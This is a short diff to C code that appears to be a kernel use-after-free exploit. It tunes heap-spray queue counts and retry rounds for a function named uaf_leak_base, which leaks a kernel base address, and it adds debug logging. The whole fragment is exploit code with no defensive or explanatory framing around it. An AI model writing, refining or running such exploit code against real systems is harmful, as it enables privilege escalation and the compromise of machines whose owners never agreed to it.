@@ -13,12 +13,12 @@
 #include <unistd.h>
 #include "text_offsets.h"
 
-#define NQ      256
+#define NQ      64
 #define PL      0x1a0
 #define NODE_PL (0x120 - 0x30)
-#define ROUNDS  30
-#define ROUNDS_OUTER 6
-#define P(...) do { printf(__VA_ARGS__); fflush(stdout); } while (0)
+#define ROUNDS  8
+#define ROUNDS_OUTER 2
+#define P(...) do { dprintf(1, __VA_ARGS__); } while (0)
 
 struct mb { long t; unsigned char m[PL]; };
 static int q[NQ];
@@ -114,8 +114,8 @@ uint64_t uaf_leak_base(void)
 	int hit, i, r, o, rc;
 	uint64_t w, cand;
 
-	setvbuf(stdout, NULL, _IONBF, 0);
 	if (!out) return 0;
+	P("98260: uaf v2 enter\n");
 	rc = spray_open();
 	P("98260: spray %s\n", rc ? strerror(errno) : "ready");
 	if (rc) return 0;
